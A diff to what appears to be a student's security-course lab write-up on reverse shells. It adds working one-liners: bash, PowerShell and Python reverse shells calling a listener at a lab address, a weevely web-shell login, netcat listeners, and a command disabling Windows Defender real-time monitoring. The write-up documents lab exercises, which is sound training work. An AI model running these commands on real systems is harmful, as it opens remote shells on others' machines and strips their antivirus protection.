@@ -46,3 +46,53 @@ Template: `nc [IP address of listener] 4449`
 > `-v`: Verbose mode. Netcat will provide more detailed information about the connection and any data that is received.
 
 `-p 4449`: This specifies the port number on which Netcat will listen. In this case, it's port 4449.
+
+
+Once I signed into rocky I used the native bash reverse shell to connect to the listener on my kali box
+```
+/bin/bash -i >& /dev/tcp/10.0.17.86/4449 0>&1
+```
+
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/81ba3ef5-036f-4bf6-ba0c-9d3b769df5ea)
+
+Do the same steps above but on weevely to access pippin this tinme, nothing changes
+
+```
+weevely http://10.0.5.25/upload/deane_weevly.php passwd1234
+```
+```
+sudo nc -lvnp 4449
+```
+```
+/bin/bash -i >& /dev/tcp/10.0.17.86/4449 0>&1
+```
+
+To run the reverse shell on my Windows box I ran the follow commands
+```
+sudo nc -lvnp 4449
+```
+
+(Need ADM Priv)
+
+```
+Set-MpPreference -DisableRealtimeMonitoring $true
+```
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.86',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/42156840-e65c-40e1-8d78-57fa66edefa8)
+
+Creating a python3 reverse shell on any of the linux targets
+
+After some research I found a script on [this](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#reverse-shell) github
+
+```
+sudo nc -lvnp 4449
+```
+```
+python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.86',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
+```
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/7350b1fe-4c25-421d-b5d1-1bcda189367c)
+
+
